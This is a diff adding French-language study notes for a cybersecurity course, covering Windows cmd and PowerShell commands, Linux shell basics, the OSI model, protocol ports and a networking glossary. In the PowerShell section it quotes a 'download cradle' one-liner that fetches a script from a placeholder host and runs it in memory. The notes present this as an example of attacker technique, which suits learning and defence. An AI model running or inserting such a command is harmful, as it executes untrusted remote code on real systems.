@@ -375,6 +375,136 @@ Set-ADAccountPassword <user> -Reset -NewPassword (Read-Host -AsSecureString -Pro
 
 ---
 
+### Ligne de commande : cmd, PowerShell, shell Linux (Command Line, module 4)
+
+**Windows cmd, commandes en plus** (en complément des commandes cmd de base vues dans la section Windows) :
+
+| Commande | Ce qu'elle fait |
+|---|---|
+| `copy` / `xcopy` | Copier des fichiers (`xcopy` pour des dossiers entiers) |
+| `move` | Déplacer ou renommer |
+| `del` / `erase` | Supprimer un fichier |
+| `md` / `mkdir` | Créer un dossier |
+| `rd` / `rmdir` | Supprimer un dossier |
+| `ren` | Renommer |
+| `tree` | Afficher l'arborescence des dossiers |
+| `hostname` | Nom de la machine |
+| `ping` | Tester si une machine répond sur le réseau |
+| `netstat -ano` | Connexions réseau actives et ports en écoute (avec le PID) |
+| `tasklist` | Liste les processus (équivalent de `ps`) |
+| `taskkill /PID <pid> /F` | Tuer un processus par son PID |
+| `shutdown /r /t 0` | Redémarrer (`/s` pour éteindre) |
+| `sfc /scannow` | Vérifier et réparer les fichiers système |
+| `set` | Afficher / définir les variables d'environnement |
+
+> En cyber : `netstat -ano`, `tasklist`, `arp -a`, `route print` servent à la reconnaissance sur une cible Windows (ports ouverts, processus, réseau interne).
+
+**Windows PowerShell** (bien plus puissant que cmd)
+
+PowerShell manipule des **objets** (pas juste du texte) et ses commandes suivent le format **Verbe-Nom** (ex : `Get-Process`, `Stop-Service`). Beaucoup ont des **alias** courts, parfois identiques à Linux.
+
+| Cmdlet (alias) | Ce qu'elle fait | Équivalent Linux |
+|---|---|---|
+| `Get-ChildItem` (`ls`, `dir`, `gci`) | Lister le contenu d'un dossier | `ls` |
+| `Set-Location` (`cd`) | Changer de dossier | `cd` |
+| `Get-Content` (`cat`, `gc`) | Afficher le contenu d'un fichier | `cat` |
+| `Copy-Item` (`cp`) | Copier | `cp` |
+| `Move-Item` (`mv`) | Déplacer / renommer | `mv` |
+| `Remove-Item` (`rm`) | Supprimer | `rm` |
+| `New-Item` | Créer un fichier ou un dossier | `touch` / `mkdir` |
+| `Get-Process` (`ps`) | Lister les processus | `ps` |
+| `Stop-Process` | Tuer un processus | `kill` |
+| `Get-Service` | Lister / gérer les services | - |
+| `Select-String` | Chercher du texte dans des fichiers | `grep` |
+| `Get-Help <cmd>` | L'aide d'une commande | `man` |
+| `Get-Command` | Lister les commandes disponibles | - |
+
+- Le **pipe** `|` existe aussi et fait passer des OBJETS : `Get-Process | Where-Object {$_.CPU -gt 100}`.
+- `Select-Object`, `Where-Object`, `Sort-Object` servent à filtrer et trier les résultats.
+
+> En cyber (très important) : **PowerShell est l'outil offensif n°1 sur Windows.** Les attaquants s'en servent pour télécharger et exécuter du code en mémoire (fileless), contourner les défenses et énumérer l'AD. Exemple à connaître, le "download cradle" : `IEX (New-Object Net.WebClient).DownloadString('http://ip/script.ps1')`. Côté défense, PowerShell est surveillé et journalisé de près.
+
+**Shell Linux, compléments (variables et scripting)**
+
+| Élément | Exemple |
+|---|---|
+| Définir une variable | `nom="Abdoulaye"` |
+| Utiliser une variable | `echo $nom` |
+| Variable d'environnement | `export PATH=$PATH:/opt/outils` |
+| Historique des commandes | `history` |
+| Rendre un script exécutable | `chmod +x script.sh` puis `./script.sh` |
+| Première ligne d'un script bash | `#!/bin/bash` |
+
+---
+
+### Networking / Réseau (module 5)
+
+**Concepts de base :**
+
+| Terme | Définition |
+|---|---|
+| Adresse IP | L'adresse logique d'une machine sur un réseau (ex : 10.10.10.5). IPv4 = 4 nombres de 0 à 255 |
+| Adresse MAC | L'adresse physique unique d'une carte réseau. Ne change pas |
+| Réseau local (LAN) | Un réseau limité (maison, bureau) |
+| Passerelle (gateway) | La porte de sortie du réseau local vers l'extérieur (souvent le routeur) |
+| Sous-réseau (subnet) | Une découpe d'un réseau. Le masque (ex : `/24`) définit sa taille |
+
+**Le modèle OSI (7 couches)** : le découpage standard d'une communication réseau, du câble jusqu'à l'application.
+
+| # | Couche | Rôle | Exemple |
+|---|---|---|---|
+| 7 | Application | Ce que l'utilisateur voit | HTTP, DNS, FTP |
+| 6 | Présentation | Format, chiffrement | TLS, encodage |
+| 5 | Session | Ouvre et maintient la connexion | - |
+| 4 | Transport | Fiabilité, ports | TCP, UDP |
+| 3 | Réseau | Adressage et routage | IP, ICMP |
+| 2 | Liaison | Adresses physiques | Ethernet, ARP, MAC |
+| 1 | Physique | Le câble, les signaux | Câble, Wi-Fi |
+
+> Le modèle **TCP/IP** est une version simplifiée en 4 couches (Application, Transport, Internet, Accès réseau).
+
+**TCP vs UDP (couche transport) :**
+- **TCP** : fiable, avec connexion (poignée de main en 3 temps), garantit l'ordre et la livraison. Web, email, fichiers.
+- **UDP** : rapide, sans connexion, sans garantie. Streaming, voix, DNS, jeux.
+
+**Protocoles cœur et leurs ports (Core Protocols) :**
+
+| Protocole | Port | Rôle |
+|---|---|---|
+| FTP | 21 | Transfert de fichiers (en clair) |
+| SSH | 22 | Connexion distante chiffrée (Linux) |
+| Telnet | 23 | Connexion distante EN CLAIR (à éviter) |
+| SMTP | 25 | Envoi d'emails |
+| DNS | 53 | Résolution de noms (nom vers IP), en TCP et UDP |
+| HTTP | 80 | Le web (en clair) |
+| POP3 | 110 | Récupération d'emails |
+| IMAP | 143 | Consultation d'emails |
+| SMB | 445 | Partage de fichiers Windows |
+| RDP | 3389 | Bureau à distance Windows |
+
+**Protocoles sécurisés (Secure Protocols)** : la version chiffrée des précédents, grâce à **TLS/SSL**.
+
+| Protocole | Port | Version sécurisée de |
+|---|---|---|
+| HTTPS | 443 | HTTP (web chiffré via TLS) |
+| SFTP / FTPS | 22 / 990 | FTP (transfert chiffré) |
+| SMTPS | 465 ou 587 | SMTP (envoi d'email chiffré) |
+| IMAPS | 993 | IMAP |
+| POP3S | 995 | POP3 |
+
+> **TLS/SSL** : le protocole qui chiffre la communication (le "S" de HTTPS). Il assure la confidentialité (personne ne lit) et l'authenticité (le serveur est bien celui qu'il prétend, via un certificat).
+
+**Autres briques (Networking Essentials) :**
+- **DHCP** : attribue automatiquement une adresse IP à une machine qui rejoint le réseau.
+- **ARP** : associe une adresse IP à une adresse MAC sur le réseau local.
+- **NAT** : permet à plusieurs machines d'un réseau privé de partager une seule IP publique.
+- **DNS** : traduit un nom de domaine (`google.com`) en adresse IP.
+- **Routeur** : relie des réseaux différents et dirige le trafic. **Switch** : relie les machines d'un même réseau local.
+
+> **En cyber (fondamental) :** tout le pentest réseau part de là. `nmap` scanne les **ports** pour trouver les services ouverts ; chaque port ouvert = une porte potentielle. Les protocoles **en clair** (HTTP, FTP, Telnet, SMTP) laissent voir identifiants et données à quiconque écoute le réseau (sniffing avec Wireshark), d'où leurs versions sécurisées (HTTPS, SSH, SFTP). Connaître les ports par cœur (22, 80, 443, 445, 3389...) fait gagner un temps fou.
+
+---
+
 ## 4. Glossaire (concepts & définitions)
 
 > Mes définitions, avec mes mots.
@@ -420,6 +550,16 @@ Set-ADAccountPassword <user> -Reset -NewPassword (Read-Host -AsSecureString -Pro
 - **NTLM** : ancien protocole d'authentification Windows (basé sur le hash du mot de passe), moins sûr que Kerberos.
 - **Forêt (Forest)** : le plus haut niveau d'organisation AD, un regroupement d'arbres de domaines.
 - **Trust (relation d'approbation)** : lien qui permet à un domaine d'accéder aux ressources d'un autre.
+- **Port** : numéro qui identifie un service sur une machine (ex : 80 = web, 22 = SSH). 65535 possibles.
+- **TCP** : protocole de transport fiable, avec connexion, qui garantit la livraison.
+- **UDP** : protocole de transport rapide, sans connexion ni garantie.
+- **Modèle OSI** : découpage d'une communication réseau en 7 couches (du physique à l'application).
+- **Adresse IP** : adresse logique d'une machine sur un réseau. **Adresse MAC** : identifiant physique de la carte réseau.
+- **DNS (Domain Name System)** : traduit un nom de domaine (google.com) en adresse IP.
+- **DHCP** : attribue automatiquement une adresse IP à une machine qui rejoint le réseau.
+- **ARP** : associe une adresse IP à une adresse MAC sur le réseau local.
+- **NAT** : partage d'une seule IP publique par plusieurs machines d'un réseau privé.
+- **TLS/SSL** : protocole qui chiffre les communications (le "S" de HTTPS), assure confidentialité et authenticité.
 
 ---
 
